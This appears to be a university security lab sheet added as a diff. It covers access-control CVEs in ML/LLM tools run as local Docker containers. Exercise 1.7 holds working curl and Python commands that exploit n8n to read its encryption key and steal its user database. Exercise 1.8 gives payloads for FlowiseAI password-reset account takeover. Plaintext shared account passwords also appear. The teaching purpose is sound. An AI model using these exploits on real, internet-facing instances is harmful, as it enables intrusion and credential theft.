@@ -1,0 +1,388 @@
+Exercises: A01:2025 – Broken Access Control
+
+1.1 CVE-2025-0628, CWE-285 LiteLLM is an open-source locally run proxy server that provides an
+OpenAI-compatible API. It interfaces with a large number of providers that do the inference. To handle
+the inference, a popular open-source inference engine is Ollama.
+In versions < 1.51.2 LiteLLM Proxy Server is vulnerable to Improper Authorization within means that
+it does not perform or incorrectly performs an authorization check when an actor attempts to access a
+resource or perform an action (it can allow, for example, user with lower priviledges access endpoints
+available only for admin users).
+(a) Using the prepared Docker Compose file, run vulnerable LiteLLM:
+docker compose -f docker-compose-cve-2025-0628.yaml up # if using Docker
+podman-compose -f docker-compose-cve-2025-0628.yaml up # if using Podman
+
+Once launched, the vulnerable LiteLLM Proxy Server will be available at http://127.0.0.1:4000.
+Default admin credentials are admin / sk-1234.
+(b) Create a new user in the application. The user should be granted only view permissions.
+(c) The LiteLLM API is available at http://127.0.0.1:4000/openapi.json. Review the API documentation to become familiar with the available endpoints.
+(d) Navigate to http://127.0.0.1:4000/ui/?userID=default_user_id and generate your API key.
+(e) Use cURL to interact with the API endpoints. For example, test the /v1/models endpoint.
+(f) Analyze the application’s authentication mechanism. Which authentication method is implemented?
+(g) Identify the endpoints that are accessible exclusively to the admin user.
+(h) Log out of the admin account and sign in as a user with only view permissions. Attempt to gain
+access to API endpoints restricted to the admin role.
+(i) Assess the severity of the identified vulnerability using the CVSS calculator.
+(j) After successful exploitation, stop the container(s):
+docker compose -f docker-compose-cve-2025-0628.yaml down # if using Docker
+podman-compose -f docker-compose-cve-2025-0628.yaml down # if using Podman
+
+1.2 CVE-2024-2217, CWE-284 Chat Chuanhu Chat provides a Lightweight and User-friendly Web-UI for
+ChatGPT or any Large Language Models(LLMs).
+In version 20240121 Chuanhu Chat is vulnerable to Improper Access Control, which means it does not
+restrict or incorrectly restricts access to a resource from an unauthorized actor.
+(a) Using Docker, run vulnerable Chuanhu Chat:
+docker run -p 11001:7860 docker.io/mazurkatarzyna/cve-2024-2217:latest # if using Docker
+podman run -p 11001:7860 docker.io/mazurkatarzyna/cve-2024-2217:latest # if using Podman
+
+Once launched, the vulnerable Chuanhu Chat will be available at http://127.0.0.1:11001.
+(b) Using cURL / BurpSuite / web browser / dirb try to find sensitive files on a server.
+(c) Using Python, try to download sensitive files you found on server in exercise 1.2b.
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+1
+
+(d) Check out how the vulnerability was fixed on Github.
+(e) Estimate the criticality level of the vulnerability using CVSS calculator.
+(f) Using Docker, run fixed version of Chuanhu Chat application:
+docker run -p 11002:7860 docker.io/mazurkatarzyna/cve-2024-2217-fix:latest # if using Docker
+podman run -p 11002:7860 docker.io/mazurkatarzyna/cve-2024-2217-fix:latest # if using Podman
+
+Once launched, the patched Chuanhu Chat will be available at http://127.0.0.1:11002.
+(g) Using exploits prepared in 1.2b and 1.2c try to find and download sensitive files from server. Did
+the attack work this time?
+(h) After successful exploitation, stop the container(s):
+docker ps && docker stop [cotainer id] # if using Docker
+podman ps && podman stop [cotainer id] # if using Podman
+
+1.3 CVE-2024-4940, CWE-601 Gradio is an open-source Python package that allows you to quickly build
+a demo or web application for your machine learning model, API, or any arbitrary Python function. You
+can then share a link to your demo or web application in just a few seconds using Gradio’s built-in sharing
+features. No JavaScript, CSS, or web hosting experience needed!
+In version 3.41.0 Gradio is vulnerable to URL Redirection to Untrusted Site (’Open Redirect’) at /file
+endpoint, which means that a web application accepts a user-controlled input that specifies a link to an
+external site, and uses that link in a Redirect. This simplifies phishing attacks.
+(a) Using Docker, run vulnerable Gradio:
+docker run -p 7860:7860 docker.io/mazurkatarzyna/cve-2024-4940:latest # if using Docker
+podman run -p 7860:7860 docker.io/mazurkatarzyna/cve-2024-4940:latest # if using Podman
+
+Once launched, the vulnerable Gradio will be available at http://127.0.0.1:7860.
+(b) Using cURL / BurpSuite / Python / web browser / ... try to perform Open Redirect attack, and
+redirect application to example website, for example example.com.
+(c) Estimate the criticality level of the vulnerability using CVSS calculator.
+(d) After successful exploitation, stop the container(s):
+docker ps && docker stop [cotainer id] # if using Docker
+podman ps && podman stop [cotainer id] # if using Podman
+
+1.4 CVE-2024-2035, CWE-1220 ZenML is a MLOps framework intended for data scientists or ML engineers looking to standardize machine learning practices.
+In version 0.55.3 ZenML is vulnerable to Insufficient Granularity of Access Control which means that
+it implements access controls via a policy or other feature with the intention to disable or restrict accesses
+(reads and/or writes) to assets in a system from untrusted agents. However, implemented access controls
+lack required granularity, which renders the control policy too broad because it allows accesses from
+unauthorized agents to the security-sensitive assets.
+(a) Using Docker, run vulnerable ZenML in vulnerable version 0.55.3:
+docker run -p 2035:8080 docker.io/mazurkatarzyna/cve-2024-2035:latest # if using Docker
+podman run -p 2035:8080 docker.io/mazurkatarzyna/cve-2024-2035:latest # if using Podman
+
+Once launched, the vulnerable ZenML will be available at http://127.0.0.1:2035.
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+2
+
+(b) Run Burp Suite and intercept all requests and responses - you’ll need them to analyze the application’s
+behavior and perform the exploitation.
+(c) Go to http://127.0.0.1:2035/settings/organization and create two users, for example user1
+and user2.
+(d) Check which endpoints are used when handling users, and observe what values are being sent in the
+requests.
+(e) Deactivate the administrator account. If successful, grant user1 admin privileges in the application.
+(f) Check out how the vulnerability was fixed on GitHub.
+(g) Estimate the criticality level of the vulnerability using CVSS calculator.
+(h) Using Docker, run fixed version of ZenML:
+docker run -p 2036:8080 docker.io/mazurkatarzyna/cve-2024-2035-fix:latest # if using Docker
+podman run -p 2036:8080 docker.io/mazurkatarzyna/cve-2024-2035-fix:latest # if using Podman
+
+Once launched, the patched ZenML will be available at http://127.0.0.1:2036.
+(i) Are you able to deactivate admin account in the fixed version of the application?
+(j) After successful exploitation, stop the container(s):
+docker ps && docker stop [cotainer id] # if using Docker
+podman ps && podman stop [cotainer id] # if using Podman
+
+1.5 CVE-2024-8021, CWE-601 Gradio is an open-source Python package that allows you to quickly build
+a demo or web application for your machine learning model, API, or any arbitrary Python function. You
+can then share a link to your demo or web application in just a few seconds using Gradio’s built-in sharing
+features. No JavaScript, CSS, or web hosting experience needed!
+In version 4.32.1 Gradio is vulnerable to URL Redirection to Untrusted Site (’Open Redirect’) at /file
+endpoint, which means that a web application accepts a user-controlled input that specifies a link to an
+external site, and uses that link in a Redirect. This simplifies phishing attacks.
+(a) Using Docker, run vulnerable Gradio:
+docker run -p 7860:7860 docker.io/mazurkatarzyna/cve-2024-8021:latest # if using Docker
+podman run -p 7860:7860 docker.io/mazurkatarzyna/cve-2024-8021:latest # if using Podman
+
+Once launched, the vulnerable Gradio will be available at http://127.0.0.1:7860.
+(b) Using cURL / BurpSuite / Python / web browser / ... try to perform Open Redirect, and redirect
+application to example website, for example example.com.
+(c) Estimate the criticality level of the vulnerability using CVSS calculator.
+(d) After successful exploitation, stop the container(s):
+docker ps && docker stop [cotainer id] # if using Docker
+podman ps && podman stop [cotainer id] # if using Podman
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+3
+
+1.6 CVE-2024-31621, CWE-94 FlowiseAI is an open-source, low-code/no-code development platform designed for building customized LLM (Large Language Model) applications and AI agents using a drag-anddrop visual interface. Built on top of LangChain, it allows users to connect various components—such as
+LLMs, prompts, data sources (PDFs, websites), and memory modules—to create complex, functional AI
+workflows without writing extensive code.
+In version 1.6.2, FlowiseAI allows a remote attacker to execute arbitrary code via a crafted script to
+the api/v1 component.
+(a) Using the prepared Docker Compose file, run vulnerable FlowiseAI:
+docker compose -f docker-compose-cve-2024-31621.yml up # if using Docker
+podman-compose -f docker-compose-cve-2024-31621.yml up # if using Podman
+
+If Docker Hub is not responding, try to use different registry:
+docker compose -f docker-compose-cve-2024-31621-ghcr.yml up # if using Docker
+podman-compose -f docker-compose-cve-2024-31621-ghcr.yml up # if using Podman
+
+Once launched, the vulnerable FlowiseAI will be available at http://127.0.0.1:31621. Default
+admin credentials are admin / Admin123!.
+(b) Run Burp Suite and intercept all requests and responses - you’ll need them to analyze the application’s
+behavior and perform the exploitation.
+(c) Create API keys, credentials, etc.
+(d) Check which endpoints are used when handling with credentials, API keys, etc.
+(e) Using cURL, attempt to perform the same requests (i.e., access sensitive data) without being authenticated.
+(f) Estimate the criticality level of the vulnerability using CVSS calculator.
+(g) After successful exploitation, stop the container(s):
+docker compose -f docker-compose-cve-2024-31621.yml down # if using Docker
+podman-compose -f docker-compose-cve-2024-31621.yml down # if using Podman
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+4
+
+1.7 CVE-2026-21858, CWE-20 n8n is a workflow automation platform that gives technical teams the flexibility of code with the speed of no-code. With 400+ integrations, native AI capabilities, and a fair-code
+license, n8n lets you build powerful automations while maintaining full control over your data and deployments.
+In version(s) < 1.121.0, it enables an attacker to access files on the underlying server through execution of certain form-based workflows. A vulnerable workflow could grant access to an unauthenticated
+remote attacker, resulting in exposure of sensitive information stored on the system and may enable
+further compromise depending on deployment configuration and workflow usage.
+CVE-2026-21858 Ni8mare exploits a Content-Type confusion bug in n8n’s form webhook handler. An
+attacker finds a public n8n form that accepts file uploads and returns the result to the user. Instead of
+sending a normal file upload request (multipart/form-data), they send a JSON request (application/json) with a path to a sensitive server file (like n8n’s config or database). Because n8n never validates
+the Content-Type before processing the upload, it blindly reads whatever filepath the attacker specified
+and sends the file contents back in the HTTP response — no authentication required. With the stolen
+encryption key and database, the attacker can forge an admin session and take full control of the server.
+(a) Using the prepared Docker Compose file, run vulnerable n8n :
+docker run -p 5678:5678 docker.io/mazurkatarzyna/cve-2026-21858 # if using Docker
+podman run -p 5678:5678 docker.io/mazurkatarzyna/cve-2026-21858 # if using Podman
+
+If Docker Hub is not responding, try to use different registry:
+docker run -p 5678:5678 ghcr.io/mazurkatarzynaumcs/cve-2026-21858 # if using Docker
+podman run -p 5678:5678 ghcr.io/mazurkatarzynaumcs/cve-2026-21858 # if using Podman
+
+Once launched, the vulnerable n8n will be available at http://127.0.0.1:5678.
+(b) Set up an admin account.
+(c) Verify that n8n is running a vulnerable version:
+curl -s http://127.0.0.1:5678/rest/settings | jq ’.data.versionCli’
+
+(d) Create a new workflow and rename it as shown below:
+
+(e) Click on plus icon (Add first step ...) and insert n8n’s On form submission:
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+5
+
+(f) Setup the form like on the image below. Copy the production URL.
+
+(g) If everything is configured correctly, run the workflow and verify that the form is working as expected:
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+6
+
+(h) Next, click on plus icon, and add another node - n8n Form / Form Ending:
+
+(i) Setup the form like on the image below:
+
+(j) Click on "Execute Workflow" — the workflow should run successfully.
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+7
+
+(k) Once it has executed successfully, switch it to Active:
+
+(l) Assume you publish the workflow on a job board to collect CVs from candidates. Copy the Production URL and publish it accordingly:
+
+(m) Since we have confirmed that the target n8n instance is vulnerable, and have already identified the
+form URL, we can proceed with a Ni8mare attack. Our objectives are to extract the encryption key
+and database contents, attempt to crack the administrator password, and — given that we have the
+instance URL — gain unauthorized access to the n8n instance.
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+8
+
+(n) First, let’s confirm we have vulnerable version of n8n:
+export TARGET="http://localhost:5678/"
+curl -s http://TARGET:5678/healthz
+curl -s http://TARGET:5678/rest/settings | jq ’.data.versionCli’
+
+(o) Let’s export the form production URL:
+export TARGET="http://localhost:5678/form/bde2ee50-80a5-4a5e-a195-20b724868c82"
+
+(p) Extract and decode encryption key from the HTML response:
+WAITING_URL=$(curl -s -X POST "$TARGET" \
+-H "Content-Type: application/json" \
+-d ’{
+"files": {
+"Resume": {
+"filepath": "/home/node/.n8n/config",
+"originalFilename": "config.json",
+"mimetype": "application/json",
+"size": 38
+}
+}
+}’ | jq -r ’.formWaitingUrl’)
+sleep 2
+curl -s "$WAITING_URL" \
+| grep -oP ’(?<=const binary = ")[^"]+’ \
+| python3 -c "import sys,json; from urllib.parse import unquote; \
+data=json.loads(unquote(sys.stdin.read().strip())); print(data[’data’])"
+
+(q) Steal users database from n8n server:
+WAITING_URL=$(curl -s -X POST "$TARGET" \
+-H "Content-Type: application/json" \
+-d ’{
+"files": {
+"Resume": {
+"filepath": "/home/node/.n8n/database.sqlite",
+"originalFilename": "db.sqlite",
+"mimetype": "application/octet-stream",
+"size": 24477696
+}
+}
+}’ | jq -r ’.formWaitingUrl’)
+sleep 3
+# Extract base64 data from HTML and decode to binary
+curl -s "$WAITING_URL" \
+| grep -oP ’(?<=const binary = ")[^"]+’ \
+| python3 -c "
+import sys, json, base64
+from urllib.parse import unquote
+raw = sys.stdin.read().strip()
+data = json.loads(unquote(raw))
+with open(’stolen.sqlite’, ’wb’) as f:
+f.write(bytes(c for c in data[’data’].encode(’latin1’)))
+print(’Database saved’)
+"
+
+(r) Using sqlite3, get all the information you can from the stolen database.
+(s) Using hashcat try to crack admin’s password. Hint: password is hashed with bcrypt.
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+9
+
+(t) Using https://www.zoomeye.ai/, https://hunter.how/ or https://leakix.net/search?scope=
+leak&q=n8n find how many n8n instances are live worldwide. For https://www.zoomeye.ai/ you
+can use the following credentials:
+student1.bsk@wp.pl
+[AOOx563~AeR
+student2.bsk@wp.pl
+%1nVYHh0g#%9
+
+Sample result from Shodan:
+
+Sample result from leakix:
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+10
+
+1.8 CVE-2025-58434, CWE-306 FlowiseAI is an open-source, low-code/no-code development platform
+designed for building customized LLM (Large Language Model) applications and AI agents using a dragand-drop visual interface. Built on top of LangChain, it allows users to connect various components—such
+as LLMs, prompts, data sources (PDFs, websites), and memory modules—to create complex, functional
+AI workflows without writing extensive code.
+In version 3.0.5 and earlier, FlowiseAI the forgot-password endpoint in Flowise returns sensitive information including a valid password reset tempToken without authentication or verification. This enables
+any attacker to generate a reset token for arbitrary users and directly reset their password, leading to a
+complete account takeover.
+(a) Before running container(s), clear all Docker data:
+docker system prune -af # if using Docker
+docker volume prune -af # if using Docker
+podman system prune -af # if using Podman
+podman volume prune -af # if using Podman
+
+(b) Using the prepared Docker Compose file, run vulnerable FlowiseAI:
+docker compose -f docker-compose-cve-2025-58434.yml up # if using Docker
+podman-compose -f docker-compose-cve-2025-58434.yml up # if using Podman
+
+Once launched, the vulnerable FlowiseAI will be available at http://127.0.0.1:3000. Default admin
+credentials are admin / Admin123!. Mail server will be available at http://127.0.0.1:8025.
+(c) Setup admin account. Provide current user credentials (admin / Admin123!) and log in.
+(d) Using cURL, attempt to reset the administrator’s password. The vulnerable endpoint is available at
+http://127.0.0.1:3000/api/v1/account/forgot-password. It accepts a POST request and requires the request body to be sent in JSON format, along with the appropriate Content-Type header.
+The JSON payload should have the following structure:
+{
+"user": {
+"email": "admins email address"
+}
+}
+
+(e) The password reset email can also be viewed in a web browser at http://127.0.0.1:8025.
+(f) The API responds directly with sensitive user information, including:
+• User ID, name, email address, hashed credential, account status, and timestamps.
+• A valid tempToken together with its expiration time, intended for password reset.
+The returned tempToken can be immediately reused in the http://127.0.0.1:3000/api/v1/account/
+reset-password endpoint to reset the password of the targeted account. This can be performed without any email verification or user interaction. Exploitation of this vulnerability requires only the
+victim’s email address, which is often easily guessable or publicly discoverable.
+(g) Use the exposed tempToken to reset the password of the targeted account. The endpoint for this action
+is http://127.0.0.1:3000/api/v1/account/reset-password, and it requires a POST request with
+a JSON payload. The request must include the Content-Type: application/json header. The
+JSON body should contain the victim’s email, the valid tempToken, and the new desired password,
+as shown below:
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+11
+
+{
+"user": {
+"email": "admins email address",
+"tempToken": "<redacted-tempToken>",
+"password": "NewSecurePassword123!"
+}
+}
+
+Sending this request will immediately reset the victim’s password without any further verification.
+This demonstrates how the previously leaked tempToken can be abused to take over an account.
+The password reset email, including the issued tempToken, can also be viewed in a web browser at
+http://127.0.0.1:8025.
+(h) After successful exploitation, stop the container(s):
+docker compose -f docker-compose-cve-2025-58434.yml down # if using Docker
+podman-compose -f docker-compose-cve-2025-58434.yml down # if using Podman
+
+IMPORTANT: When implementing forgot password feature yourself, do not return reset tokens or sensitive account details in API responses. Tokens must only be delivered securely via the
+registered email channel. Ensure forgot-password responds with a generic success message regardless
+of input, to avoid user enumeration. Require strong validation of the tempToken (e.g., single-use,
+short expiry, tied to request origin, validated against email delivery).
+(i) Using https://www.zoomeye.ai/, https://hunter.how/ or https://leakix.net/search?scope=
+service&q=flowiseai find how many FlowiseAI instances are live worldwide. For https://www.
+zoomeye.ai/ you can use the following credentials:
+student1.bsk@wp.pl
+[AOOx563~AeR
+student2.bsk@wp.pl
+%1nVYHh0g#%9
+
+Sample result from Shodan:
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+12
+
+Sample result from leakix:
+
+OWASP Top Ten 2025 in ML / LLM applications | Katarzyna Mazur
+
+13
+
+
